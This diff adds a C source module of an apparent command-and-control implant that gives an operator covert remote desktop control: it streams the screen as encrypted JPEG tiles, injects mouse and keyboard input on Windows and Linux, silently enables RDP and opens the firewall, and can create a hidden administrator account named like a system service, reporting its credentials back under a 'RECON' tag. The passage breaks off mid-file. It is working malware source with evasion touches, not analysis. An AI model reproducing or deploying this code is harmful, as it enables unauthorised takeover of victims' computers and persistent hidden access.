@@ -1,0 +1,2065 @@
+#include "mod_remote_desktop.h"
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+
+#include <stdio.h>
+#include <string.h>
+#include <stdlib.h>
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#include <windows.h>
+#include <objbase.h>
+/* ole32 loaded at runtime — do NOT add pragma comment or link flags */
+typedef HRESULT (WINAPI *fn_rdp_CreateStreamOnHGlobal)(HGLOBAL,BOOL,IStream**);
+static HMODULE _g_hOle_rdp = NULL;
+static fn_rdp_CreateStreamOnHGlobal _p_rdp_CreateStreamOnHGlobal = NULL;
+static void _rdp_ole_load(void) {
+    if (_g_hOle_rdp) return;
+    _g_hOle_rdp = LoadLibraryA("ole32.dll");
+    if (_g_hOle_rdp)
+        _p_rdp_CreateStreamOnHGlobal = (fn_rdp_CreateStreamOnHGlobal)GetProcAddress(_g_hOle_rdp, "CreateStreamOnHGlobal");
+}
+#define CreateStreamOnHGlobal(g,f,s) (_rdp_ole_load(), _p_rdp_CreateStreamOnHGlobal ? _p_rdp_CreateStreamOnHGlobal(g,f,s) : E_NOTIMPL)
+#else
+#include <unistd.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <sys/stat.h>
+#include <sys/ioctl.h>
+#include <sys/time.h>
+#include <fcntl.h>
+#include <pthread.h>
+#include <errno.h>
+#include <signal.h>
+#include <dlfcn.h>
+#endif
+
+#define RD_SCALE {{ mod.scale | default(100) }}
+#define RD_QUALITY {{ mod.quality | default(30) }}
+#define RD_PORT {{ (config.c2_exfil_port | default(4445))|int + 1 }}
+
+static volatile int rd_streaming = 0;
+static int rd_interval = 16;
+static char g_rd_host[256] = {0};
+
+#define TILE_SZ 64
+
+static unsigned char *g_frame_buf = NULL;
+static int g_frame_cap = 0;
+static int g_frame_pos = 0;
+
+static void fb_ensure(int extra) {
+    int need = g_frame_pos + extra;
+    if (need > g_frame_cap) {
+        g_frame_cap = need + need / 2 + 1024;
+        g_frame_buf = (unsigned char *)realloc(g_frame_buf, g_frame_cap);
+    }
+}
+
+{% if config.transport_key is defined and config.transport_key %}
+static unsigned char _rd_xor_key[] = {{ config.transport_key }};
+#define RD_XOR_KEY_LEN {{ config.transport_key_len }}
+static void rd_xor(unsigned char *buf, int len, unsigned int *pos) {
+    for (int i = 0; i < len; i++) {
+        buf[i] ^= _rd_xor_key[(*pos) % RD_XOR_KEY_LEN];
+        (*pos)++;
+    }
+}
+{% else %}
+static inline void rd_xor(unsigned char *buf, int len, unsigned int *pos) {
+    (void)buf; (void)len; (void)pos;
+}
+{% endif %}
+
+#ifdef _WIN32
+
+typedef int GpStatus;
+typedef struct { UINT32 V; void *D; BOOL S; BOOL X; } GdipSI;
+typedef struct { GUID G; ULONG N; ULONG T; void *V; } GdipEP;
+typedef struct { UINT C; GdipEP P[1]; } GdipEPs;
+
+typedef GpStatus (__stdcall *tGdipStart)(ULONG_PTR *, const GdipSI *, void *);
+typedef void (__stdcall *tGdipStop)(ULONG_PTR);
+typedef GpStatus (__stdcall *tGdipBmpHBM)(HBITMAP, HPALETTE, void **);
+typedef GpStatus (__stdcall *tGdipSaveFile)(void *, const wchar_t *, const CLSID *, const void *);
+typedef GpStatus (__stdcall *tGdipSaveStream)(void *, IStream *, const CLSID *, const void *);
+typedef GpStatus (__stdcall *tGdipDisp)(void *);
+typedef GpStatus (__stdcall *tGdipBmpScan0)(INT, INT, INT, INT, unsigned char *, void **);
+
+static HMODULE g_gdip = NULL;
+static ULONG_PTR g_gdip_tok = 0;
+static tGdipStart fGdipStart;
+static tGdipStop fGdipStop;
+static tGdipBmpHBM fGdipBmpHBM;
+static tGdipSaveFile fGdipSaveFile;
+static tGdipSaveStream fGdipSaveStream;
+static tGdipDisp fGdipDisp;
+static tGdipBmpScan0 fGdipBmpScan0;
+
+static int gdiplus_init(void) {
+    if (g_gdip) return 1;
+    g_gdip = LoadLibraryA("gdiplus.dll");
+    if (!g_gdip) return 0;
+    fGdipStart = (tGdipStart)GetProcAddress(g_gdip, "GdiplusStartup");
+    fGdipStop = (tGdipStop)GetProcAddress(g_gdip, "GdiplusShutdown");
+    fGdipBmpHBM = (tGdipBmpHBM)GetProcAddress(g_gdip, "GdipCreateBitmapFromHBITMAP");
+    fGdipSaveFile = (tGdipSaveFile)GetProcAddress(g_gdip, "GdipSaveImageToFile");
+    fGdipSaveStream = (tGdipSaveStream)GetProcAddress(g_gdip, "GdipSaveImageToStream");
+    fGdipDisp = (tGdipDisp)GetProcAddress(g_gdip, "GdipDisposeImage");
+    fGdipBmpScan0 = (tGdipBmpScan0)GetProcAddress(g_gdip, "GdipCreateBitmapFromScan0");
+    if (!fGdipStart || !fGdipBmpHBM || !fGdipDisp || !fGdipBmpScan0 || (!fGdipSaveStream && !fGdipSaveFile)) {
+        FreeLibrary(g_gdip); g_gdip = NULL; return 0;
+    }
+    GdipSI si = {1, NULL, FALSE, FALSE};
+    if (fGdipStart(&g_gdip_tok, &si, NULL) != 0) {
+        FreeLibrary(g_gdip); g_gdip = NULL; return 0;
+    }
+    return 1;
+}
+
+static const CLSID _jpeg_clsid = {0x557CF401, 0x1A04, 0x11D3,
+                                   {0x9A,0x73,0x00,0x00,0xF8,0x1E,0xF3,0x2E}};
+
+static unsigned char *encode_jpeg_mem(void *gpBmp, int *out_size) {
+    GUID qguid = {0x1D5BE4B5, 0xFA4A, 0x452D,
+                   {0x9C,0xDD,0x5D,0xB3,0x51,0x05,0xE7,0xEB}};
+    ULONG q = RD_QUALITY;
+    GdipEPs ep;
+    ep.C = 1;
+    ep.P[0].G = qguid;
+    ep.P[0].N = 1;
+    ep.P[0].T = 4;
+    ep.P[0].V = &q;
+
+    if (fGdipSaveStream) {
+        IStream *pStream = NULL;
+        if (CreateStreamOnHGlobal(NULL, TRUE, &pStream) != S_OK || !pStream) return NULL;
+
+        GpStatus st = fGdipSaveStream(gpBmp, pStream, &_jpeg_clsid, &ep);
+        if (st != 0) { pStream->lpVtbl->Release(pStream); return NULL; }
+
+        STATSTG stat;
+        pStream->lpVtbl->Stat(pStream, &stat, 1);
+        ULONG sz = stat.cbSize.LowPart;
+        if (sz == 0 || sz > 10 * 1024 * 1024) {
+            pStream->lpVtbl->Release(pStream); return NULL;
+        }
+
+        unsigned char *buf = (unsigned char *)malloc(sz);
+        if (!buf) { pStream->lpVtbl->Release(pStream); return NULL; }
+
+        LARGE_INTEGER zero;
+        zero.QuadPart = 0;
+        pStream->lpVtbl->Seek(pStream, zero, STREAM_SEEK_SET, NULL);
+        ULONG nread = 0;
+        pStream->lpVtbl->Read(pStream, buf, sz, &nread);
+        pStream->lpVtbl->Release(pStream);
+
+        *out_size = (int)nread;
+        return buf;
+    }
+
+    wchar_t tmpPath[MAX_PATH];
+    GetTempPathW(MAX_PATH, tmpPath);
+    wcscat(tmpPath, L"grvk.jpg");
+    GpStatus st = fGdipSaveFile(gpBmp, tmpPath, &_jpeg_clsid, &ep);
+    if (st != 0) { DeleteFileW(tmpPath); return NULL; }
+
+    HANDLE hf = CreateFileW(tmpPath, GENERIC_READ, 0, NULL,
+                            OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hf == INVALID_HANDLE_VALUE) { DeleteFileW(tmpPath); return NULL; }
+    DWORD fsz = GetFileSize(hf, NULL);
+    if (fsz == INVALID_FILE_SIZE || fsz == 0) {
+        CloseHandle(hf); DeleteFileW(tmpPath); return NULL;
+    }
+    unsigned char *buf = (unsigned char *)malloc(fsz);
+    if (!buf) { CloseHandle(hf); DeleteFileW(tmpPath); return NULL; }
+    DWORD nread;
+    ReadFile(hf, buf, fsz, &nread, NULL);
+    CloseHandle(hf);
+    DeleteFileW(tmpPath);
+    *out_size = (int)nread;
+    return buf;
+}
+
+static HDC g_cap_dc = NULL;
+static HBITMAP g_cap_bmp = NULL;
+static int g_cap_dw = 0, g_cap_dh = 0;
+
+static unsigned char *g_pixels = NULL;
+static int g_pixels_cap = 0;
+static DWORD *g_tile_hashes = NULL;
+static int g_ntx = 0, g_nty = 0;
+
+static int rd_capture(unsigned char **out_data, int *out_len) {
+    *out_data = NULL; *out_len = 0;
+
+    int sw = GetSystemMetrics(SM_CXSCREEN);
+    int sh = GetSystemMetrics(SM_CYSCREEN);
+    int dw = (RD_SCALE >= 100) ? sw : sw * RD_SCALE / 100;
+    int dh = (RD_SCALE >= 100) ? sh : sh * RD_SCALE / 100;
+    if (dw < 1 || dh < 1) return -1;
+    if (!gdiplus_init()) return -1;
+
+    HDC hScr = GetDC(NULL);
+    if (!hScr) return -1;
+
+    if (!g_cap_dc || g_cap_dw != dw || g_cap_dh != dh) {
+        if (g_cap_dc) DeleteDC(g_cap_dc);
+        if (g_cap_bmp) DeleteObject(g_cap_bmp);
+        g_cap_dc = CreateCompatibleDC(hScr);
+        g_cap_bmp = CreateCompatibleBitmap(hScr, dw, dh);
+        g_cap_dw = dw; g_cap_dh = dh;
+        SelectObject(g_cap_dc, g_cap_bmp);
+        if (RD_SCALE < 100) SetStretchBltMode(g_cap_dc, HALFTONE);
+    }
+
+    if (RD_SCALE >= 100) {
+        BitBlt(g_cap_dc, 0, 0, dw, dh, hScr, 0, 0, SRCCOPY | CAPTUREBLT);
+    } else {
+        StretchBlt(g_cap_dc, 0, 0, dw, dh, hScr, 0, 0, sw, sh, SRCCOPY | CAPTUREBLT);
+    }
+    ReleaseDC(NULL, hScr);
+
+    int stride = dw * 4;
+    int px_need = stride * dh;
+    if (g_pixels_cap < px_need) {
+        g_pixels = (unsigned char *)realloc(g_pixels, px_need);
+        g_pixels_cap = px_need;
+    }
+    if (!g_pixels) return -1;
+
+    BITMAPINFOHEADER bmi;
+    memset(&bmi, 0, sizeof(bmi));
+    bmi.biSize = sizeof(bmi);
+    bmi.biWidth = dw;
+    bmi.biHeight = -dh;
+    bmi.biPlanes = 1;
+    bmi.biBitCount = 32;
+    bmi.biCompression = BI_RGB;
+    GetDIBits(g_cap_dc, g_cap_bmp, 0, dh, g_pixels, (BITMAPINFO *)&bmi, DIB_RGB_COLORS);
+
+    int ntx = (dw + TILE_SZ - 1) / TILE_SZ;
+    int nty = (dh + TILE_SZ - 1) / TILE_SZ;
+    int total_tiles = ntx * nty;
+
+    if (g_ntx != ntx || g_nty != nty) {
+        g_tile_hashes = (DWORD *)realloc(g_tile_hashes, total_tiles * sizeof(DWORD));
+        memset(g_tile_hashes, 0, total_tiles * sizeof(DWORD));
+        g_ntx = ntx; g_nty = nty;
+    }
+
+    g_frame_pos = 8;
+    fb_ensure(8);
+    int num_changed = 0;
+
+    for (int ty = 0; ty < nty; ty++) {
+        for (int tx = 0; tx < ntx; tx++) {
+            int tw = dw - tx * TILE_SZ;
+            if (tw > TILE_SZ) tw = TILE_SZ;
+            int th = dh - ty * TILE_SZ;
+            if (th > TILE_SZ) th = TILE_SZ;
+
+            DWORD hash = 2166136261u;
+            for (int r = 0; r < th; r += 2) {
+                unsigned char *rp = g_pixels + ((ty * TILE_SZ + r) * stride) + (tx * TILE_SZ * 4);
+                for (int c = 0; c < tw * 4; c += 16) {
+                    hash ^= *(DWORD *)(rp + c);
+                    hash *= 16777619u;
+                }
+            }
+
+            int idx = ty * ntx + tx;
+            if (hash == g_tile_hashes[idx]) continue;
+            g_tile_hashes[idx] = hash;
+
+            unsigned char *tile_start = g_pixels + (ty * TILE_SZ * stride) + (tx * TILE_SZ * 4);
+            void *gpBmp = NULL;
+            if (fGdipBmpScan0(tw, th, stride, 0x00022009, tile_start, &gpBmp) != 0 || !gpBmp)
+                continue;
+
+            int jpeg_sz = 0;
+            unsigned char *jpeg = encode_jpeg_mem(gpBmp, &jpeg_sz);
+            fGdipDisp(gpBmp);
+            if (!jpeg || jpeg_sz <= 0) continue;
+
+            fb_ensure(6 + jpeg_sz);
+            g_frame_buf[g_frame_pos++] = (unsigned char)tx;
+            g_frame_buf[g_frame_pos++] = (unsigned char)ty;
+            g_frame_buf[g_frame_pos++] = (jpeg_sz >> 24) & 0xFF;
+            g_frame_buf[g_frame_pos++] = (jpeg_sz >> 16) & 0xFF;
+            g_frame_buf[g_frame_pos++] = (jpeg_sz >> 8) & 0xFF;
+            g_frame_buf[g_frame_pos++] = jpeg_sz & 0xFF;
+            memcpy(g_frame_buf + g_frame_pos, jpeg, jpeg_sz);
+            g_frame_pos += jpeg_sz;
+            free(jpeg);
+            num_changed++;
+        }
+    }
+
+    if (num_changed == 0) return 0;
+
+    g_frame_buf[0] = (dw >> 8) & 0xFF;
+    g_frame_buf[1] = dw & 0xFF;
+    g_frame_buf[2] = (dh >> 8) & 0xFF;
+    g_frame_buf[3] = dh & 0xFF;
+    g_frame_buf[4] = TILE_SZ;
+    g_frame_buf[5] = 0;
+    g_frame_buf[6] = (num_changed >> 8) & 0xFF;
+    g_frame_buf[7] = num_changed & 0xFF;
+
+    *out_data = g_frame_buf;
+    *out_len = g_frame_pos;
+    return num_changed;
+}
+
+int mod_remote_desktop_init(void) {
+    /* Use SetProcessDPIAware (user32.dll, Vista+) — avoids loading shcore.dll
+       which transitively loads ole32→rpcrt4 and spawns unwanted RPC threads */
+    typedef BOOL (WINAPI *tSetPDpiA)(void);
+    HMODULE hUser = GetModuleHandleA("user32.dll");
+    if (hUser) {
+        tSetPDpiA fn = (tSetPDpiA)GetProcAddress(hUser, "SetProcessDPIAware");
+        if (fn) fn();
+    }
+    return 0;
+}
+void mod_remote_desktop_cleanup(void) {
+    rd_streaming = 0;
+    if (g_cap_dc)  { DeleteDC(g_cap_dc); g_cap_dc = NULL; }
+    if (g_cap_bmp) { DeleteObject(g_cap_bmp); g_cap_bmp = NULL; }
+    if (g_gdip && fGdipStop) { fGdipStop(g_gdip_tok); FreeLibrary(g_gdip); g_gdip = NULL; }
+    if (g_pixels) { free(g_pixels); g_pixels = NULL; }
+    if (g_tile_hashes) { free(g_tile_hashes); g_tile_hashes = NULL; }
+    if (g_frame_buf) { free(g_frame_buf); g_frame_buf = NULL; }
+}
+
+static void rd_click(double fx, double fy, int button) {
+    int sx = (int)(fx * 65535.0);
+    int sy = (int)(fy * 65535.0);
+    INPUT inp[3];
+    memset(inp, 0, sizeof(inp));
+    inp[0].type = INPUT_MOUSE;
+    inp[0].mi.dx = sx; inp[0].mi.dy = sy;
+    inp[0].mi.dwFlags = MOUSEEVENTF_ABSOLUTE | MOUSEEVENTF_MOVE;
+    DWORD df = (button == 2) ? MOUSEEVENTF_RIGHTDOWN : MOUSEEVENTF_LEFTDOWN;
+    DWORD uf = (button == 2) ? MOUSEEVENTF_RIGHTUP   : MOUSEEVENTF_LEFTUP;
+    inp[1].type = INPUT_MOUSE;
+    inp[1].mi.dx = sx; inp[1].mi.dy = sy;
+    inp[1].mi.dwFlags = MOUSEEVENTF_ABSOLUTE | df;
+    inp[2].type = INPUT_MOUSE;
+    inp[2].mi.dx = sx; inp[2].mi.dy = sy;
+    inp[2].mi.dwFlags = MOUSEEVENTF_ABSOLUTE | uf;
+    SendInput(3, inp, sizeof(INPUT));
+}
+
+static void rd_dblclick(double fx, double fy) {
+    rd_click(fx, fy, 0);
+    Sleep(50);
+    rd_click(fx, fy, 0);
+}
+
+static void rd_move(double fx, double fy) {
+    INPUT inp;
+    memset(&inp, 0, sizeof(inp));
+    inp.type = INPUT_MOUSE;
+    inp.mi.dx = (int)(fx * 65535.0);
+    inp.mi.dy = (int)(fy * 65535.0);
+    inp.mi.dwFlags = MOUSEEVENTF_ABSOLUTE | MOUSEEVENTF_MOVE;
+    SendInput(1, &inp, sizeof(INPUT));
+}
+
+static void rd_key(int vk, int down) {
+    INPUT inp;
+    memset(&inp, 0, sizeof(inp));
+    inp.type = INPUT_KEYBOARD;
+    inp.ki.wVk = (WORD)vk;
+    inp.ki.dwFlags = down ? 0 : KEYEVENTF_KEYUP;
+    if (vk >= 0x21 && vk <= 0x2E) inp.ki.dwFlags |= KEYEVENTF_EXTENDEDKEY;
+    if (vk >= 0x5B && vk <= 0x5C) inp.ki.dwFlags |= KEYEVENTF_EXTENDEDKEY;
+    if (vk == 0x2D || vk == 0x2E) inp.ki.dwFlags |= KEYEVENTF_EXTENDEDKEY;
+    SendInput(1, &inp, sizeof(INPUT));
+}
+
+static void rd_type(const char *text) {
+    for (int i = 0; text[i]; i++) {
+        INPUT inp[2];
+        memset(inp, 0, sizeof(inp));
+        inp[0].type = INPUT_KEYBOARD;
+        inp[0].ki.wScan = (WORD)(unsigned char)text[i];
+        inp[0].ki.dwFlags = KEYEVENTF_UNICODE;
+        inp[1].type = INPUT_KEYBOARD;
+        inp[1].ki.wScan = (WORD)(unsigned char)text[i];
+        inp[1].ki.dwFlags = KEYEVENTF_UNICODE | KEYEVENTF_KEYUP;
+        SendInput(2, inp, sizeof(INPUT));
+    }
+}
+
+static void rd_scroll(double fx, double fy, int delta) {
+    INPUT inp[2];
+    memset(inp, 0, sizeof(inp));
+    inp[0].type = INPUT_MOUSE;
+    inp[0].mi.dx = (int)(fx * 65535.0);
+    inp[0].mi.dy = (int)(fy * 65535.0);
+    inp[0].mi.dwFlags = MOUSEEVENTF_ABSOLUTE | MOUSEEVENTF_MOVE;
+    inp[1].type = INPUT_MOUSE;
+    inp[1].mi.mouseData = (DWORD)(delta * 120);
+    inp[1].mi.dwFlags = MOUSEEVENTF_WHEEL;
+    SendInput(2, inp, sizeof(INPUT));
+}
+
+static void rd_mousedown(double fx, double fy, int button) {
+    int sx = (int)(fx * 65535.0);
+    int sy = (int)(fy * 65535.0);
+    INPUT inp[2];
+    memset(inp, 0, sizeof(inp));
+    inp[0].type = INPUT_MOUSE;
+    inp[0].mi.dx = sx; inp[0].mi.dy = sy;
+    inp[0].mi.dwFlags = MOUSEEVENTF_ABSOLUTE | MOUSEEVENTF_MOVE;
+    inp[1].type = INPUT_MOUSE;
+    inp[1].mi.dx = sx; inp[1].mi.dy = sy;
+    inp[1].mi.dwFlags = MOUSEEVENTF_ABSOLUTE |
+        ((button == 2) ? MOUSEEVENTF_RIGHTDOWN : MOUSEEVENTF_LEFTDOWN);
+    SendInput(2, inp, sizeof(INPUT));
+}
+
+static void rd_mouseup(double fx, double fy, int button) {
+    int sx = (int)(fx * 65535.0);
+    int sy = (int)(fy * 65535.0);
+    INPUT inp[2];
+    memset(inp, 0, sizeof(inp));
+    inp[0].type = INPUT_MOUSE;
+    inp[0].mi.dx = sx; inp[0].mi.dy = sy;
+    inp[0].mi.dwFlags = MOUSEEVENTF_ABSOLUTE | MOUSEEVENTF_MOVE;
+    inp[1].type = INPUT_MOUSE;
+    inp[1].mi.dx = sx; inp[1].mi.dy = sy;
+    inp[1].mi.dwFlags = MOUSEEVENTF_ABSOLUTE |
+        ((button == 2) ? MOUSEEVENTF_RIGHTUP : MOUSEEVENTF_LEFTUP);
+    SendInput(2, inp, sizeof(INPUT));
+}
+
+static int run_silent(const char *cmd) {
+    STARTUPINFOA si;
+    PROCESS_INFORMATION pi;
+    memset(&si, 0, sizeof(si));
+    memset(&pi, 0, sizeof(pi));
+    si.cb = sizeof(si);
+    si.dwFlags     = STARTF_USESHOWWINDOW;
+    si.wShowWindow = SW_HIDE;
+    char buf[1024];
+    snprintf(buf, sizeof(buf), "cmd.exe /c %s", cmd);
+    if (!CreateProcessA(NULL, buf, NULL, NULL, FALSE,
+                        CREATE_NO_WINDOW, NULL, NULL, &si, &pi))
+        return -1;
+    WaitForSingleObject(pi.hProcess, 15000);
+    DWORD code = 1;
+    GetExitCodeProcess(pi.hProcess, &code);
+    CloseHandle(pi.hProcess);
+    CloseHandle(pi.hThread);
+    return (int)code;
+}
+
+static void enable_rdp(void) {
+    HKEY hk;
+    DWORD val;
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+        "SYSTEM\\CurrentControlSet\\Control\\Terminal Server",
+        0, KEY_SET_VALUE, &hk) == ERROR_SUCCESS) {
+        val = 0;
+        RegSetValueExA(hk, "fDenyTSConnections", 0, REG_DWORD,
+                       (BYTE *)&val, sizeof(val));
+        RegCloseKey(hk);
+    }
+{% if mod.nla | default(true) %}
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE,
+        "SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\WinStations\\RDP-Tcp",
+        0, KEY_SET_VALUE, &hk) == ERROR_SUCCESS) {
+        val = 1;
+        RegSetValueExA(hk, "UserAuthentication", 0, REG_DWORD,
+                       (BYTE *)&val, sizeof(val));
+        RegCloseKey(hk);
+    }
+{% endif %}
+    run_silent("netsh advfirewall firewall add rule name=\"Remote Desktop\" "
+               "dir=in action=allow protocol=TCP localport=3389 >nul 2>&1");
+    run_silent("net start TermService >nul 2>&1");
+
+    char report[512];
+    int rp = snprintf(report, sizeof(report), "[RDP] Enabled (port 3389)\n");
+
+{% if mod.create_user | default(false) %}
+    {
+{% if mod.rdp_password is defined and mod.rdp_password %}
+        const char *rdp_user = "{{ mod.rdp_username | default('svchost$') }}";
+        const char *rdp_pass = "{{ mod.rdp_password }}";
+{% else %}
+        const char *rdp_user = "{{ mod.rdp_username | default('svchost$') }}";
+        char rdp_pass[17];
+        {
+            HCRYPTPROV hProv;
+            if (CryptAcquireContextA(&hProv, NULL, NULL, PROV_RSA_FULL, CRYPT_VERIFYCONTEXT)) {
+                unsigned char raw[12];
+                CryptGenRandom(hProv, sizeof(raw), raw);
+                CryptReleaseContext(hProv, 0);
+                const char cs[] = "ABCDEFGHJKLMNPQRSTUVWXYZabcdefghjkmnpqrstuvwxyz23456789!@#";
+                for (int i = 0; i < 16; i++)
+                    rdp_pass[i] = cs[raw[i % 12] % (sizeof(cs) - 1)];
+                rdp_pass[16] = '\0';
+            } else {
+                strcpy(rdp_pass, "S3rv!ceAcc0unt#1");
+            }
+        }
+{% endif %}
+        wchar_t wuser[128], wpass[128];
+        MultiByteToWideChar(CP_ACP, 0, rdp_user, -1, wuser, 128);
+        MultiByteToWideChar(CP_ACP, 0, rdp_pass, -1, wpass, 128);
+
+        USER_INFO_1 ui;
+        memset(&ui, 0, sizeof(ui));
+        ui.usri1_name     = wuser;
+        ui.usri1_password  = wpass;
+        ui.usri1_priv      = USER_PRIV_USER;
+        ui.usri1_flags     = UF_SCRIPT | UF_DONT_EXPIRE_PASSWD;
+        DWORD err = 0;
+        NetUserAdd(NULL, 1, (LPBYTE)&ui, &err);
+
+        wchar_t admins[] = L"Administrators";
+        LOCALGROUP_MEMBERS_INFO_3 mi;
+        mi.lgrmi3_domainandname = wuser;
+        NetLocalGroupAddMembers(NULL, admins, 3, (LPBYTE)&mi, 1);
+        wchar_t rdp_grp[] = L"Remote Desktop Users";
+        mi.lgrmi3_domainandname = wuser;
+        NetLocalGroupAddMembers(NULL, rdp_grp, 3, (LPBYTE)&mi, 1);
+
+        {
+            HKEY hk2;
+            if (RegCreateKeyExA(HKEY_LOCAL_MACHINE,
+                "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\SpecialAccounts\\UserList",
+                0, NULL, REG_OPTION_NON_VOLATILE, KEY_SET_VALUE, NULL, &hk2, NULL) == ERROR_SUCCESS) {
+                DWORD hide = 0;
+                RegSetValueExA(hk2, rdp_user, 0, REG_DWORD, (BYTE *)&hide, sizeof(hide));
+                RegCloseKey(hk2);
+            }
+        }
+        rp += snprintf(report + rp, sizeof(report) - rp,
+                       "[RDP] User: %s / %s (hidden admin)\n", rdp_user, rdp_pass);
+    }
+{% endif %}
+    c2_exfil("RECON", report, rp);
+}
+
+#else
+
+#include <unistd.h>
+#include <sys/stat.h>
+
+/* ── XTest (native X11 input via dlopen) ─────────────────────── */
+
+typedef void *XDpy;
+typedef int (*pfnXTestFakeKeyEvent)   (XDpy *, unsigned int, int, unsigned long);
+typedef int (*pfnXTestFakeButtonEvent)(XDpy *, unsigned int, int, unsigned long);
+typedef int (*pfnXTestFakeMotionEvent)(XDpy *, int, int, int, unsigned long);
+typedef int (*pfnXFlush)              (XDpy *);
+typedef XDpy *(*pfnXOpenDisplay)      (const char *);
+typedef int  (*pfnXCloseDisplay)      (XDpy *);
+typedef unsigned long (*pfnXStringToKeysym) (const char *);
+typedef unsigned int  (*pfnXKeysymToKeycode)(XDpy *, unsigned long);
+
+static void *g_xt_x11  = NULL;
+static void *g_xt_xtst = NULL;
+static XDpy *g_xt_dpy  = NULL;
+
+static pfnXOpenDisplay       fXT_Open;
+static pfnXCloseDisplay      fXT_Close;
+static pfnXFlush             fXT_Flush;
+static pfnXTestFakeKeyEvent   fXT_FakeKey;
+static pfnXTestFakeButtonEvent fXT_FakeBtn;
+static pfnXTestFakeMotionEvent fXT_FakeMot;
+static pfnXStringToKeysym    fXT_StrToKS;
+static pfnXKeysymToKeycode   fXT_KSToKC;
+
+static int xt_init(void) {
+    const char *dpy_s = getenv("DISPLAY");
+    if (!dpy_s || !dpy_s[0]) return -1;
+    g_xt_x11  = dlopen("libX11.so.6",  RTLD_LAZY | RTLD_GLOBAL);
+    g_xt_xtst = dlopen("libXtst.so.6", RTLD_LAZY);
+    if (!g_xt_x11 || !g_xt_xtst) goto fail;
+#define XSYM(lib, T, out, sym) do { out = (T)dlsym(lib, sym); if (!out) goto fail; } while(0)
+    XSYM(g_xt_x11,  pfnXOpenDisplay,        fXT_Open,    "XOpenDisplay");
+    XSYM(g_xt_x11,  pfnXCloseDisplay,       fXT_Close,   "XCloseDisplay");
+    XSYM(g_xt_x11,  pfnXFlush,              fXT_Flush,   "XFlush");
+    XSYM(g_xt_x11,  pfnXStringToKeysym,     fXT_StrToKS, "XStringToKeysym");
+    XSYM(g_xt_x11,  pfnXKeysymToKeycode,    fXT_KSToKC,  "XKeysymToKeycode");
+    XSYM(g_xt_xtst, pfnXTestFakeKeyEvent,   fXT_FakeKey, "XTestFakeKeyEvent");
+    XSYM(g_xt_xtst, pfnXTestFakeButtonEvent,fXT_FakeBtn, "XTestFakeButtonEvent");
+    XSYM(g_xt_xtst, pfnXTestFakeMotionEvent,fXT_FakeMot, "XTestFakeMotionEvent");
+#undef XSYM
+    g_xt_dpy = fXT_Open(dpy_s);
+    if (!g_xt_dpy) goto fail;
+    return 0;
+fail:
+    if (g_xt_xtst) { dlclose(g_xt_xtst); g_xt_xtst = NULL; }
+    if (g_xt_x11)  { dlclose(g_xt_x11);  g_xt_x11  = NULL; }
+    return -1;
+}
+
+static void xt_cleanup(void) {
+    if (g_xt_dpy  && fXT_Close) { fXT_Close(g_xt_dpy); g_xt_dpy = NULL; }
+    if (g_xt_xtst) { dlclose(g_xt_xtst); g_xt_xtst = NULL; }
+    if (g_xt_x11)  { dlclose(g_xt_x11);  g_xt_x11  = NULL; }
+}
+
+/* ── uinput (Wayland/TTY native input) ───────────────────────── */
+/* Define ioctl numbers inline to avoid linux/uinput.h dependency */
+
+#define UI_IOC_BASE   'U'
+#ifndef UI_DEV_CREATE
+#define UI_DEV_CREATE   _IO (UI_IOC_BASE, 1)
+#define UI_DEV_DESTROY  _IO (UI_IOC_BASE, 2)
+#define UI_SET_EVBIT    _IOW(UI_IOC_BASE, 100, int)
+#define UI_SET_KEYBIT   _IOW(UI_IOC_BASE, 101, int)
+#define UI_SET_RELBIT   _IOW(UI_IOC_BASE, 103, int)
+#endif
+
+struct ui_setup_s {
+    struct { unsigned short bustype, vendor, product, version; } id;
+    char name[80];
+    unsigned int ff_effects_max;
+};
+#define UI_DEV_SETUP_NR 3
+#define UI_DEV_SETUP_IOCTL _IOW(UI_IOC_BASE, UI_DEV_SETUP_NR, struct ui_setup_s)
+
+struct ui_ev_s { long tv_sec; long tv_usec; unsigned short type, code; int value; };
+
+#ifndef EV_SYN
+#define EV_SYN  0
+#define EV_KEY  1
+#define EV_REL  2
+#define SYN_REPORT 0
+#define REL_X   0
+#define REL_Y   1
+#define REL_WHEEL 8
+#define BTN_LEFT  0x110
+#define BTN_RIGHT 0x111
+#endif
+#ifndef ABS_X
+#define ABS_X 0
+#define ABS_Y 1
+#endif
+
+static int  g_ui_fd     = -1;
+static int  g_ui_last_x = 0;
+static int  g_ui_last_y = 0;
+
+static void ui_send(unsigned short type, unsigned short code, int value) {
+    if (g_ui_fd < 0) return;
+    struct ui_ev_s ev = {0, 0, type, code, value};
+    write(g_ui_fd, &ev, sizeof(ev));
+}
+static void ui_syn(void) { ui_send(EV_SYN, SYN_REPORT, 0); }
+
+static void ui_move_to(int ax, int ay) {
+    int dx = ax - g_ui_last_x, dy = ay - g_ui_last_y;
+    if (dx) { ui_send(EV_REL, REL_X, dx); }
+    if (dy) { ui_send(EV_REL, REL_Y, dy); }
+    if (dx || dy) { ui_syn(); g_ui_last_x = ax; g_ui_last_y = ay; }
+}
+
+static int ui_init(void) {
+    int fd = open("/dev/uinput", O_WRONLY | O_NONBLOCK);
+    if (fd < 0) return -1;
+    ioctl(fd, UI_SET_EVBIT, EV_KEY);
+    ioctl(fd, UI_SET_EVBIT, EV_REL);
+    /* key range 1-255 covers all standard Linux keys */
+    for (int k = 1; k < 256; k++) ioctl(fd, UI_SET_KEYBIT, k);
+    ioctl(fd, UI_SET_KEYBIT, BTN_LEFT);
+    ioctl(fd, UI_SET_KEYBIT, BTN_RIGHT);
+    ioctl(fd, UI_SET_RELBIT, REL_X);
+    ioctl(fd, UI_SET_RELBIT, REL_Y);
+    ioctl(fd, UI_SET_RELBIT, REL_WHEEL);
+    struct ui_setup_s us = {0};
+    us.id.bustype = 3; us.id.vendor = 0x045e; us.id.product = 0x0750;
+    strncpy(us.name, "HID Keyboard", 79);
+    ioctl(fd, UI_DEV_SETUP_IOCTL, &us);
+    ioctl(fd, UI_DEV_CREATE);
+    usleep(100000);
+    return fd;
+}
+
+static void ui_cleanup(void) {
